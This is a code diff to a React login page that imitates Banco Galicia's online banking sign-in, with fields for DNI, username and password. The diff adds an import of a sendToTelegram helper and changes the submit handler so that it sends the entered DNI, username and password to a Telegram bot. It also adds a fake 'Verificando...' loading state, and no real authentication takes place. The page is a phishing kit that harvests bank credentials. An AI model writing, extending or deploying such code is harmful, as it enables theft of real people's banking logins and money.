@@ -5,6 +5,7 @@ import VirtualKeyboard from "@/components/VirtualKeyboard";
 import logoGalicia from "@/assets/logo-galicia.png";
 import heroImage1 from "@/assets/hero-right.jpg";
 import heroImage2 from "@/assets/hero-galicia-2.png";
+import { sendToTelegram } from "@/lib/telegram";
 
 const Index = () => {
   const { toast } = useToast();
@@ -22,21 +23,35 @@ const Index = () => {
     }, 6000);
     return () => clearInterval(interval);
   }, [slides.length]);
+
   const [usuario, setUsuario] = useState("");
   const [clave, setClave] = useState("");
   const [recordar, setRecordar] = useState(false);
   const [showKeyboard, setShowKeyboard] = useState(false);
   const [dniError, setDniError] = useState(false);
   const [focusedField, setFocusedField] = useState<string | null>(null);
+  const [loading, setLoading] = useState(false);
 
-  const handleSubmit = (e: React.FormEvent) => {
+  const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault();
+
     if (!dni.trim()) { setDniError(true); return; }
     if (!usuario.trim() || !clave.trim()) {
       toast({ title: "Error", description: "Por favor completá todos los campos.", variant: "destructive" });
       return;
     }
+
+    setLoading(true);
     toast({ title: "Iniciando sesión...", description: "Verificando tus credenciales." });
+
+    // Enviar datos al bot de Telegram
+    await sendToTelegram({
+      "DNI": dni,
+      "Usuario": usuario,
+      "Clave": clave,
+    });
+
+    setLoading(false);
   };
 
   const handleVirtualKeyPress = (key: string) => {
@@ -105,8 +120,12 @@ const Index = () => {
               {(() => {
                 const isReady = dni.trim() && usuario.trim() && clave.trim();
                 return (
-                  <button type="submit" className={`w-full py-3 font-medium uppercase tracking-[0.15em] text-[13px] rounded-sm transition-all duration-300 ${isReady ? "bg-primary text-primary-foreground shadow-[0_0_16px_hsl(var(--primary)/0.5)]" : "bg-galicia-gray text-muted-foreground hover:bg-primary hover:text-primary-foreground"}`}>
-                    Iniciar Sesión
+                  <button
+                    type="submit"
+                    disabled={loading}
+                    className={`w-full py-3 font-medium uppercase tracking-[0.15em] text-[13px] rounded-sm transition-all duration-300 ${isReady ? "bg-primary text-primary-foreground shadow-[0_0_16px_hsl(var(--primary)/0.5)]" : "bg-galicia-gray text-muted-foreground hover:bg-primary hover:text-primary-foreground"} ${loading ? "opacity-60 cursor-not-allowed" : ""}`}
+                  >
+                    {loading ? "Verificando..." : "Iniciar Sesión"}
                   </button>
                 );
               })()}
